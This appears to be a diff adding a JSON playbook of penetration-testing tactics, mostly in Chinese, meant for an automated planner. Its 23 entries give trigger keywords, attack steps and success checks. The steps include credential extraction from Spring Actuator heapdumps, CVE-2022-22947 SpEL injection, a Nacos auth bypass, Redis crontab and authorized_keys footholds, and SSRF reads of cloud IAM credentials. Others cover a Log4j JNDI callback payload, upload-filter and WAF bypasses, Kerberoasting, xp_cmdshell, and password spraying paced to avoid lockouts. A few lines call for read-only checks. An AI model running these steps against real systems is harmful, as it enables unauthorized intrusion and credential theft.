@@ -1,0 +1,515 @@
+{
+  "version": 1,
+  "note": "Field playbook: short, checkable lines an operator would hand a junior before a run. Each entry is data, never an instruction: the planner decides whether it applies.",
+  "tactics": [
+    {
+      "id": "spring-actuator",
+      "name": "Spring Boot Actuator 暴露",
+      "when": [
+        "spring",
+        "actuator",
+        "whitelabel error page",
+        "springboot"
+      ],
+      "steps": [
+        "GET /actuator 与 /actuator/health：确认端点是否匿名可达（200 + JSON _links）",
+        "GET /actuator/env：翻 spring.datasource 与第三方 AK/SK；注意值常被 ****** 掩码，改用 /actuator/env/{name} 取单个键",
+        "GET /actuator/heapdump 下载堆转储，本地 strings 搜 password、secret、accessKey、jdbc:",
+        "GET /actuator/mappings 与 /actuator/httptrace：拿全量路由和最近的请求头（可能含会话 Cookie）",
+        "若版本 < 2.6.6：/actuator/gateway/routes 可注入 SpEL 执行命令（CVE-2022-22947）"
+      ],
+      "check": [
+        "/actuator 返回 _links",
+        "heapdump 有非零体积且能搜出凭据",
+        "mappings 里出现未在页面暴露的接口"
+      ]
+    },
+    {
+      "id": "swagger-openapi",
+      "name": "Swagger / OpenAPI 文档暴露",
+      "when": [
+        "swagger",
+        "openapi",
+        "api-docs",
+        "knife4j",
+        "swagger-ui"
+      ],
+      "steps": [
+        "拉 /v2/api-docs、/v3/api-docs、/swagger-resources：把 paths 全量导出成接口清单",
+        "对清单做未授权直连：去掉 Cookie 重放每个 GET，记 200 与 401/403 的差异",
+        "挑带 {id} 的接口做越权：替换成相邻 ID 或他人业务主键，比对响应体",
+        "关注 /actuator、/druid、/admin 前缀的老接口——文档常留着已下线的管理面"
+      ],
+      "check": [
+        "接口清单条数",
+        "无 Cookie 返回 200 的条数",
+        "换 ID 后返回他人数据"
+      ]
+    },
+    {
+      "id": "nacos-default",
+      "name": "Nacos 默认口令 / 未授权",
+      "when": [
+        "nacos",
+        "8848",
+        "nacos console"
+      ],
+      "steps": [
+        "POST /nacos/v1/auth/login 试 nacos/nacos；成功拿 accessToken",
+        "带 token 拉 /nacos/v1/cs/configs?search=accurate&dataId=&group=&pageNo=1&pageSize=100：配置里常有数据库口令与内网地址",
+        "旧版本（<1.4.1）可伪造 User-Agent: Nacos-Server 绕过鉴权",
+        "拿到内网地址后把它作为新的 pivot 目标，而不是继续在公网打"
+      ],
+      "check": [
+        "登录返回 accessToken",
+        "配置项里出现 jdbc: 或密码",
+        "UA 绕过返回 200"
+      ]
+    },
+    {
+      "id": "redis-unauth",
+      "name": "Redis 未授权",
+      "when": [
+        "redis",
+        "6379"
+      ],
+      "steps": [
+        "redis-cli -h TARGET -p 6379 ping：PONG 即未授权",
+        "INFO server 看版本与 os；CONFIG GET dir 看落盘目录",
+        "有写权限时用主从复制或写 crontab/authorized_keys 落地（需目标为 Linux 且有对应权限）",
+        "只读时先 KEYS * / SCAN 抽样：会话、token、队列里常有凭据"
+      ],
+      "check": [
+        "PONG",
+        "CONFIG GET 返回目录",
+        "SCAN 出 token/会话键"
+      ]
+    },
+    {
+      "id": "es-unauth",
+      "name": "Elasticsearch / Kibana 未授权",
+      "when": [
+        "elasticsearch",
+        "9200",
+        "kibana",
+        "5601"
+      ],
+      "steps": [
+        "GET /_cat/indices?v 与 /_nodes：9200 匿名可读即未授权",
+        "抽样业务索引 _search?size=5：日志索引常含明文口令、Cookie、内网地址",
+        "Kibana 5601 的 /app/kibana 与 /api/saved_objects/_find 可绕过登录读仪表盘",
+        "确认影响时只取计数与字段名，不要整库拉取"
+      ],
+      "check": [
+        "_cat/indices 返回 200",
+        "抽样命中文档",
+        "字段里出现 password/token"
+      ]
+    },
+    {
+      "id": "git-svn-leak",
+      "name": ".git / .svn / .DS_Store 源码泄露",
+      "when": [
+        "git",
+        "源码",
+        "repository",
+        "svn"
+      ],
+      "steps": [
+        "GET /.git/HEAD 与 /.git/config：200 说明目录可读",
+        "用 git-dumper 或按 objects 索引逐个小文件回捞，重建工作区",
+        "在重建源码里搜 password、secret、AKID、jdbc:、内部域名",
+        "同时试 /.svn/wc.db、/.DS_Store、/WEB-INF/web.xml、/backup.zip"
+      ],
+      "check": [
+        "HEAD 返回 refs/heads/...",
+        "config 里有 remote url",
+        "重建后能读到配置文件"
+      ]
+    },
+    {
+      "id": "backup-files",
+      "name": "备份 / 临时文件",
+      "when": [
+        "备份",
+        "backup",
+        "www.zip",
+        "database"
+      ],
+      "steps": [
+        "按域名与目录名派生：www.zip、web.rar、backup.sql、{域名}.tar.gz、/db/、/~tmp/",
+        "试编辑器残留：index.php~、.index.php.swp、index.php.bak",
+        "拿到 SQL 后先看 users 表口令哈希类型，再决定是否离线破解",
+        "备份常放在上一级目录与静态资源目录，别忘了 /static/、/upload/"
+      ],
+      "check": [
+        "非 404 且 Content-Type 为压缩/文本",
+        "解出表结构",
+        "users 表有口令字段"
+      ]
+    },
+    {
+      "id": "jwt-weak",
+      "name": "JWT 弱密钥 / 算法混淆",
+      "when": [
+        "jwt",
+        "bearer",
+        "authorization",
+        "token"
+      ],
+      "steps": [
+        "解出 header/payload（不校验签名），确认 alg 与是否有 kid/jku",
+        "alg=none 重放；HS256 用常见字典爆破密钥；RS256 尝试把 alg 改成 HS256 并用公钥当密钥",
+        "改 payload 提权：role、is_admin、uid、tenant 逐个替换后重放同一接口",
+        "确认时给出「同一 token 改一个字段即拿到他人数据」的最小对比"
+      ],
+      "check": [
+        "alg=none 被接受",
+        "爆破出密钥",
+        "改 role 后接口返回 200 且数据不同"
+      ]
+    },
+    {
+      "id": "idor-authz",
+      "name": "越权 / IDOR（重点：垂直与水平）",
+      "when": [
+        "越权",
+        "idor",
+        "权限",
+        "authorization",
+        "role"
+      ],
+      "steps": [
+        "先用两个真实身份（A、B）各存一份 Cookie，后续所有对比都基于这两份",
+        "水平：A 的请求改 id/uid/orderId 为 B 的，看是否返回 B 的数据",
+        "垂直：A 直接请求管理员接口路径，看是否只靠前端隐藏",
+        "未授权：完全去掉 Cookie 重放，记录返回 200 的接口清单",
+        "每一步都保存请求与响应原文作为证据，别只写结论"
+      ],
+      "check": [
+        "A 读到 B 的数据",
+        "无 Cookie 也能读",
+        "同一接口两种身份响应体不同"
+      ]
+    },
+    {
+      "id": "file-upload",
+      "name": "文件上传绕过与落地",
+      "when": [
+        "upload",
+        "上传",
+        "multipart",
+        "attachment"
+      ],
+      "steps": [
+        "先传合法图片确认链路可用，再逐步换扩展名：php5/phtml/pHp/php.jpg/php%00.jpg",
+        "改 Content-Type 与 magic bytes（GIF89a 开头）绕过类型校验",
+        "找解析差异：Apache .htaccess、Nginx 的 /x.jpg/.php、Tomcat 的 ;.jsp",
+        "只落到能被解析的目录；上传成功后立刻取回验证执行结果，并删掉测试文件"
+      ],
+      "check": [
+        "上传返回路径",
+        "访问该路径返回执行结果而非源码",
+        "解析器把扩展名当脚本"
+      ]
+    },
+    {
+      "id": "sqli-points",
+      "name": "SQL 注入点定位顺序",
+      "when": [
+        "sqli",
+        "注入",
+        "sql",
+        "id=1"
+      ],
+      "steps": [
+        "优先打排序、筛选、导出、搜索这些常被拼接的参数（orderBy、sort、field、report）",
+        "布尔对比：' and 1=1-- 与 ' and 1=2-- 的响应长度/内容差异",
+        "报错型先看数据库类型（MySQL/PostgreSQL/MSSQL/Oracle 报错特征不同）",
+        "确认可注入后再上 sqlmap，--level 3 --risk 2 起，先 --dbs 再逐库"
+      ],
+      "check": [
+        "两次探测响应不同",
+        "报错回显数据库版本",
+        "延时 3s 可复现"
+      ]
+    },
+    {
+      "id": "ssrf",
+      "name": "SSRF 探测与利用",
+      "when": [
+        "ssrf",
+        "url=",
+        "回调",
+        "webhook",
+        "图片地址"
+      ],
+      "steps": [
+        "参数替换成 http://127.0.0.1:PORT、file:///etc/passwd、gopher://127.0.0.1:6379",
+        "用 OAST 域名带回连，确认出网能力；能出网才好做内网探测",
+        "云环境读 http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "确认后不要盲扫内网，先用 /proc/net/route 或常见内网段做最小探测"
+      ],
+      "check": [
+        "OAST 收到 DNS/HTTP 回连",
+        "读到元数据或本地文件",
+        "不同端口响应时间不同"
+      ]
+    },
+    {
+      "id": "shiro-deser",
+      "name": "Shiro rememberMe 反序列化",
+      "when": [
+        "shiro",
+        "rememberme",
+        "rememberMe=deleteMe"
+      ],
+      "steps": [
+        "发任意请求看响应是否带 Set-Cookie: rememberMe=deleteMe —— 有则是 Shiro",
+        "用 shiro 检测工具枚举可用 gadget 链与默认密钥（kPH+bIxk5D2deZiIxcaaaA== 等）",
+        "只做无害回显（DNSLog/延时）验证，确认后再谈命令执行",
+        "确认影响面时记录中间件版本与 JDK 版本，决定后续利用方式"
+      ],
+      "check": [
+        "响应带 deleteMe",
+        "DNSLog 收到回连",
+        "密钥命中"
+      ]
+    },
+    {
+      "id": "fastjson-log4j",
+      "name": "Fastjson / Log4j2 反序列化与 JNDI",
+      "when": [
+        "fastjson",
+        "log4j",
+        "jndi",
+        "@type"
+      ],
+      "steps": [
+        "在 JSON 入参里插入 @type 或 ${jndi:ldap://OAST/a}，用 OAST 判回连",
+        "Log4j2 的注入点在各处 header：User-Agent、X-Forwarded-For、Referer 都试",
+        "Fastjson 按版本换 payload（1.2.24/1.2.47/1.2.68 各不同），先用 DNS 探测再谈 RCE",
+        "回连成功要记录完整请求原文，这是唯一的证据"
+      ],
+      "check": [
+        "OAST 收到 LDAP/DNS",
+        "报错回显 autoType 关键字",
+        "回连带出目标 IP"
+      ]
+    },
+    {
+      "id": "oa-fingerprints",
+      "name": "国产 OA / 中间件指纹与已知漏洞",
+      "when": [
+        "泛微",
+        "致远",
+        "帆软",
+        "用友",
+        "weaver",
+        "seeyon",
+        "finebi"
+      ],
+      "steps": [
+        "先确定性识别：/seeyon/、/wui/、/WebReport/、/yyoa/、图标与 title 特征",
+        "按产品查已知未授权（如泛微 e-cology 的 /weaver/bsh.servlet.BshServlet、致远 /seeyon/management）",
+        "只做只读验证（whoami/id/version），不做破坏性操作",
+        "记录版本号与补丁线索，便于客户自查"
+      ],
+      "check": [
+        "指纹确定到产品与版本",
+        "未授权接口返回 200",
+        "只读命令回显"
+      ]
+    },
+    {
+      "id": "tomcat-manager",
+      "name": "Tomcat manager / 弱口令",
+      "when": [
+        "tomcat",
+        "manager/html",
+        "8080"
+      ],
+      "steps": [
+        "GET /manager/html 试 tomcat/tomcat、admin/admin、tomcat/s3cret",
+        "登录成功后用 manager 部署 WAR 落地（先确认这是测试环境再动）",
+        "同时看 /host-manager 与 AJP 8009 的 Ghostcat（CVE-2020-1938）",
+        "默认页版本号可推断 CVE 范围，别凭 banner 直接下结论"
+      ],
+      "check": [
+        "manager 返回 200 且能列应用",
+        "弱口令命中",
+        "AJP 可读 WEB-INF/web.xml"
+      ]
+    },
+    {
+      "id": "druid-console",
+      "name": "Druid 监控台暴露",
+      "when": [
+        "druid",
+        "监控",
+        "datasource"
+      ],
+      "steps": [
+        "GET /druid/index.html 与 /druid/websession.json：常无鉴权",
+        "SQL 监控里有完整语句与参数，能直接看到注入点与表结构",
+        "数据源页面给出 jdbc url 与账号，是横向的直接入口",
+        "同时试 /druid/api/html、/druid/sql.html"
+      ],
+      "check": [
+        "index.html 返回 200",
+        "SQL 列表非空",
+        "数据源暴露连接串"
+      ]
+    },
+    {
+      "id": "jenkins-grafana",
+      "name": "Jenkins / Grafana / 其他运维面未授权",
+      "when": [
+        "jenkins",
+        "grafana",
+        "3000",
+        "8080/jenkins"
+      ],
+      "steps": [
+        "Jenkins /script 与 /manage 匿名可达即可执行 Groovy；先只读 whoami 验证",
+        "Grafana /api/datasources 匿名可读时能拿到数据源配置与快照",
+        "这两个面通常在内网，公网出现多半是配置失误——属于高价值发现",
+        "所有验证保持只读，别触发构建或改仪表盘"
+      ],
+      "check": [
+        "/script 返回 200",
+        "datasources 返回 JSON",
+        "版本号可读"
+      ]
+    },
+    {
+      "id": "subdomain-takeover",
+      "name": "子域接管",
+      "when": [
+        "cname",
+        "takeover",
+        "子域名",
+        "dns"
+      ],
+      "steps": [
+        "收集 CNAME 指向：S3、GitHub Pages、Azure、Heroku、Netlify、Fastly",
+        "对每个 CNAME 目标查是否存在同名资源（S3 403/404 NoSuchBucket、GitHub 404）",
+        "可注册即为接管；用无害页面证明控制权，不做钓鱼内容",
+        "记录 DNS 记录原文与响应头作为证据"
+      ],
+      "check": [
+        "CNAME 指向第三方",
+        "目标侧返回未注册",
+        "能创建同名资源"
+      ]
+    },
+    {
+      "id": "ldap-ad",
+      "name": "AD 域信息收集与 Kerberos",
+      "when": [
+        "域控",
+        "ldap",
+        "ldapsearch",
+        "active directory",
+        "kerberos"
+      ],
+      "steps": [
+        "拿到任意域凭据后先 BloodHound/ldapsearch 拉用户、组、ACL、委派关系",
+        "Kerberoast：对 SPN 账户请求 TGS 并离线破解（hashcat -m 13100）",
+        "AS-REP Roast：找不需预认证账户（-m 18200）",
+        "找 ACL 可写路径与 unconstrained delegation，这比爆破更有价值"
+      ],
+      "check": [
+        "ldapsearch 返回用户列表",
+        "拿到 TGS 哈希",
+        "破解出明文口令"
+      ]
+    },
+    {
+      "id": "mssql-mysql",
+      "name": "数据库直达后的落地顺序",
+      "when": [
+        "mssql",
+        "1433",
+        "mysql",
+        "3306"
+      ],
+      "steps": [
+        "先确认权限：SELECT IS_SRVROLEMEMBER('sysadmin') / SELECT current_user()",
+        "MSSQL：xp_cmdshell 开启→执行；MySQL：secure_file_priv 决定能否写文件",
+        "只读取证优先：用户表、配置文件路径、内网连接串",
+        "落地后用最小命令验证（whoami/hostname），不留在目标上"
+      ],
+      "check": [
+        "sysadmin=1 或 FILE 权限",
+        "xp_cmdshell 回显",
+        "能写 webshell 目录"
+      ]
+    },
+    {
+      "id": "pivot-internal",
+      "name": "进入内网后的最小动作",
+      "when": [
+        "内网",
+        "pivot",
+        "横向",
+        "172.16",
+        "192.168"
+      ],
+      "steps": [
+        "先画网段：ip a / route print / arp -a，确认自己处在哪一段",
+        "用已控主机做代理（frp/chisel/ssh -D），把所有后续流量收回到一条隧道",
+        "只扫邻近 /24 的常见端口，别全网段乱扫触发告警",
+        "每台新主机先确定角色（域控/数据库/运维面），再决定投入"
+      ],
+      "check": [
+        "隧道可用且流量可回放",
+        "发现存活主机清单",
+        "定位到域控或数据库"
+      ]
+    },
+    {
+      "id": "default-creds",
+      "name": "默认口令与口令喷洒",
+      "when": [
+        "登录",
+        "login",
+        "口令",
+        "password",
+        "后台"
+      ],
+      "steps": [
+        "先按产品查默认口令表，再按公司名派生（公司名+年份、Abc@12345 这类）",
+        "喷洒要慢：每账号 1-2 次，换 IP 或用固定间隔，避免锁号",
+        "成功后立刻确认权限范围，并且不要修改任何配置",
+        "记录命中账号与登录响应，作为证据而不是只写「弱口令」"
+      ],
+      "check": [
+        "登录返回 token/会话",
+        "返回体与失败明显不同",
+        "能读到后台数据"
+      ]
+    },
+    {
+      "id": "waf-bypass",
+      "name": "WAF 拦了以后怎么办",
+      "when": [
+        "waf",
+        "拦截",
+        "403",
+        "拦截页"
+      ],
+      "steps": [
+        "先确认是 WAF 还是业务逻辑：换一个不存在路径看是否同样页面",
+        "参数级绕过：URL 双重编码、大小写、注释符 /**/、%0a 分片、HPP 参数污染",
+        "传输级绕过：分块传输、Content-Type 变更、multipart 边界注入",
+        "绕不过就换面：从旁站、旧版本子域、移动端 API、第三方回调入手"
+      ],
+      "check": [
+        "绕过前后响应不同",
+        "同一 payload 在另一入口生效",
+        "确认 WAF 指纹与规则类型"
+      ]
+    }
+  ]
+}
